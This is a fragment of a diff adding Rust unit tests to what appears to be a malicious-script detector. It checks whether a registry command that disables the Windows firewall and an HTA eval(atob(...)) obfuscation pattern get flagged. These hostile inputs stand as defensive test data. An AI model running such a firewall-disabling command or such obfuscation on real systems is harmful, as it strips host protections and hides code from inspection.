+        let fw_off = "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\SharedAccess\\Parameters\\FirewallPolicy\\StandardProfile\" /v EnableFirewall /t REG_DWORD /d 0 /f\r\n";
+        let fw_on = "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\SharedAccess\\Parameters\\FirewallPolicy\\StandardProfile\" /v EnableFirewall /t REG_DWORD /d 1 /f\r\n";
+        assert!(ids(fw_off, "bat").contains(&"defense_firewall_disable".to_string()));
+        assert!(!ids(fw_on, "bat").contains(&"defense_firewall_disable".to_string()));
+    }
+
+    #[test]
+    fn eval_decode_requires_execution_context() {
+        assert!(ids("<html><script>eval(atob(\"YWxlcnQoMSk=\"));</script></html>", "hta")
+            .contains(&"obf_eval_decode".to_string()));
+        assert!(!ids("<html><script>var x = atob(\"aGVsbG8=\");</script></html>", "hta")
+            .contains(&"obf_eval_decode".to_string()));
     }
 }
